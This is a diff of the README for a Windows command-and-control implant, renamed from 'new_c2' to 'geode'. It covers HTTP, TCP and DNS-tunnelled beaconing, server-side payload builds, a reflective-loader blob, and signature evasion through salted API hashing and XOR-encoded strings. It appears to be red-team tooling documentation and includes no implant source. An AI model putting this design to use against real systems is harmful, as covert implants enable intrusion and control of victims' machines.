@@ -1,8 +1,8 @@
-# new_c2 implant
+# geode implant
 
 Pure-C Windows beacon. Polls the server over HTTP, raw TCP or DNS
 (build-time choice), executes dispatched tasks, and reports results on the
-next check-in. Check-ins and responses are binary NC2 TLV frames
+next check-in. Check-ins and responses are binary Halite TLV frames
 (`src/wire.{c,h}`, byte-pinned against the server's `wire.cr` by the spec
 suite) — no JSON or base64 on the wire. No runtime dependencies beyond the
 Windows API (ws2_32, advapi32, iphlpapi, gdi32; GDI+ for screenshots is
@@ -17,8 +17,8 @@ reflective loaders — see [PIC blob](#pic-blob).
 Cross-compiles from Linux with mingw-w64 (tested with GCC 16.2, x86_64):
 
 ```sh
-make            # produces build/newc2.exe (CRT-free: -nostdlib, system DLLs only)
-make pic        # produces build/newc2.bin (raw PIC blob, x64 only)
+make            # produces build/geode.exe (CRT-free: -nostdlib, system DLLs only)
+make pic        # produces build/geode.bin (raw PIC blob, x64 only)
 make blobtest   # build/test/tools/blobtest.exe (reflective-loader harness)
 make bof_sample # build/bof_sample.obj (BOF authoring sample — see BOFs)
 make boftest    # build/boftest.exe (standalone BOF loader harness)
@@ -29,13 +29,13 @@ Transport and sleep primitive are baked in with the same `-D` mechanism the
 payload builder uses (defaults in parentheses):
 
 ```
--DNEWC2_TRANSPORT='"http"'|'"tcp"'|'"dns"'   (http)
--DNEWC2_SLEEP_TECH='"win32"'|'"nt"'|'"sys"'   (win32)
--DNEWC2_DEBUG                        (debug logging to the console)
+-DHALITE_TRANSPORT='"http"'|'"tcp"'|'"dns"'   (http)
+-DHALITE_SLEEP_TECH='"win32"'|'"nt"'|'"sys"'   (win32)
+-DHALITE_DEBUG                        (debug logging to the console)
 ```
 
 - `http` — one plain HTTP/1.1 connection per check-in (ws2_32).
-- `tcp` — one raw TCP connection per check-in, NC2 frames verbatim with no
+- `tcp` — one raw TCP connection per check-in, Halite frames verbatim with no
   HTTP framing (the agent key rides in-frame); needs a `tcp` listener.
 - `dns` — beacon hidden in chunked TXT queries against the listener's
   `dns_domain`; needs a DNS listener on the server side.
@@ -45,7 +45,7 @@ payload builder uses (defaults in parentheses):
 ## Usage
 
 ```
-newc2.exe [host] [port] [agent_id] [agent_key] [payload_id] [kill_epoch]
+geode.exe [host] [port] [agent_id] [agent_key] [payload_id] [kill_epoch]
 ```
 
 - `host` — server hostname/IP (default `127.0.0.1`)
@@ -55,8 +55,8 @@ newc2.exe [host] [port] [agent_id] [agent_key] [payload_id] [kill_epoch]
   (plus the collected identity) and the server answers with a fresh
   `agent_id`/`agent_key`, kept in memory from then on
 - `kill_epoch` — UTC epoch seconds the implant exits at (overrides a baked
-  `NEWC2_KILL_EPOCH`; `0` clears it). Handy for manual kill-date testing
-  without a rebuild: `newc2.exe 127.0.0.1 3000 "" "" 42 $(date -d '1 minute' +%s)`
+  `HALITE_KILL_EPOCH`; `0` clears it). Handy for manual kill-date testing
+  without a rebuild: `geode.exe 127.0.0.1 3000 "" "" 42 $(date -d '1 minute' +%s)`
 
 A server-built payload needs no arguments at all: everything is baked in.
 Nothing environment-variable related is read — configuration comes only from
@@ -65,9 +65,9 @@ Nothing environment-variable related is read — configuration comes only from
 Examples:
 
 ```sh
-newc2.exe                                  # server-built payload: registers itself
-newc2.exe 10.0.0.5 3000 9f2c1a... 4b7e...  # pre-registered agent
-newc2.exe 10.0.0.5 3000 "" "" 42           # register against payload id 42
+geode.exe                                  # server-built payload: registers itself
+geode.exe 10.0.0.5 3000 9f2c1a... 4b7e...  # pre-registered agent
+geode.exe 10.0.0.5 3000 "" "" 42           # register against payload id 42
 ```
 
 ## Server-built payloads
@@ -77,9 +77,9 @@ The server compiles the implant itself (`POST
 generated via listeners, which also supply the callback host/port). It runs
 plain `make` against this tree, parameterized for the purpose (`BUILD`, `OUT`
 / `PIC_OUT`, `EXTRA_CPPFLAGS`), and bakes the config in with `-D` defines:
-`-DNEWC2_HOST=… -DNEWC2_PORT=… -DNEWC2_PAYLOAD_ID=… -DNEWC2_SLEEP=…
--DNEWC2_JITTER=…`, plus `-DNEWC2_TRANSPORT=…` / `-DNEWC2_SLEEP_TECH=…` /
-`-DNEWC2_KILL_EPOCH=…` / `-DNEWC2_DEBUG` when the payload asks for them.
+`-DHALITE_HOST=… -DHALITE_PORT=… -DHALITE_PAYLOAD_ID=… -DHALITE_SLEEP=…
+-DHALITE_JITTER=…`, plus `-DHALITE_TRANSPORT=…` / `-DHALITE_SLEEP_TECH=…` /
+`-DHALITE_KILL_EPOCH=…` / `-DHALITE_DEBUG` when the payload asks for them.
 Command-line arguments still override anything baked in. No agent name/key
 is baked in: the agent record is created when the implant first checks in
 with its payload id.
@@ -99,16 +99,16 @@ Three artifact shapes come out of the same source tree:
 - Results are only dropped after a check-in carrying them is acknowledged,
   so a flaky link does not lose task output.
 - `kill` task: sends one final result-carrying check-in, then exits.
-- Kill date (`NEWC2_KILL_EPOCH`, baked from the payload's `kill_date`): the
+- Kill date (`HALITE_KILL_EPOCH`, baked from the payload's `kill_date`): the
   UTC wall clock is checked at startup and at the top of every beacon cycle;
   once it reaches the epoch the implant exits cleanly — no farewell
   check-in, matching Cobalt Strike's kill-date behavior. `0` (the default)
   disables the check; the command line can override it (see Usage).
 - Console output: neither build links a CRT, so the exe's fatal/usage
-  messages and every `-DNEWC2_DEBUG` line go through msvcrt's `printf`,
+  messages and every `-DHALITE_DEBUG` line go through msvcrt's `printf`,
   resolved lazily with `LoadLibraryA`/`GetProcAddress` (falling back to
   `OutputDebugStringA` when msvcrt is unavailable). Debug builds also
-  mirror every `newc2 [Nms]: ...` line to `OutputDebugStringA`, so
+  mirror every `geode [Nms]: ...` line to `OutputDebugStringA`, so
   Sysinternals DebugView shows them whether the implant runs from a
   terminal or as a manually mapped PIC blob.
 
@@ -162,10 +162,10 @@ Notes:
 
 ## PIC blob
 
-`make pic` produces `build/newc2.bin` (~50 KB): a manual-map-ready PE image
-for reflective loaders. The same sources compile with `-DNEWC2_PIC -fPIC`
+`make pic` produces `build/geode.bin` (~50 KB): a manual-map-ready PE image
+for reflective loaders. The same sources compile with `-DHALITE_PIC -fPIC`
 and link `-nostdlib` with `pic_main` as the entry, through the layout in
-`tools/newc2.ld` — that keeps `.text`, `.data`, `.rdata`, `.bss` (zero-filled,
+`tools/geode.ld` — that keeps `.text`, `.data`, `.rdata`, `.bss` (zero-filled,
 no file data) and `.reloc`, and discards the `.edata`/`.pdata`/`.xdata`/
 `.idata` remnants of a PE link. The exe build links `-nostdlib` the same way
 (`exe_entry` is its PE entry), so neither artifact carries a CRT.
@@ -181,13 +181,13 @@ exe build. The single source of truth for names is `src/api_names.def` (an
 X-macro list): the exe build expands it into a plaintext `GetProcAddress`
 table, and the build-time generator `tools/mkhash.c` expands the same list
 into the PIC build's generated hash constants (`$(BUILD)/gen/pic_hash.h`).
-`NEWC2_HASH_SALT` (a fresh random value per server-side build, passed by
+`HALITE_HASH_SALT` (a fresh random value per server-side build, passed by
 `server/src/builder.cr`) seeds the hash and the XOR key, so no two blobs
 share a signature surface; runtime strings outside the table (optional
 module names, GDI+ entry points, `printf`) are XOR-encoded in the blob and
 decoded onto the stack at the point of use. Allocation and string formatting
 are self-implemented (`pic_alloc.c`, `pic_fmt.c`, `pic_mem.c`) — both builds
-define `NEWC2_NO_CRT`, so nothing ever routes through a runtime CRT malloc.
+define `HALITE_NO_CRT`, so nothing ever routes through a runtime CRT malloc.
 
 **Loader contract** (normative; mirrored in `docs/protocol.md`):
 
@@ -206,7 +206,7 @@ harness implementing exactly that contract, for verifying a blob on Windows:
 
 ```sh
 make blobtest
-blobtest.exe build/newc2.bin 15   # map, relocate, call entry, beacon 15 s
+blobtest.exe build/geode.bin 15   # map, relocate, call entry, beacon 15 s
 ```
 
 x64 only — the blob is a single-architecture artifact and the server rejects
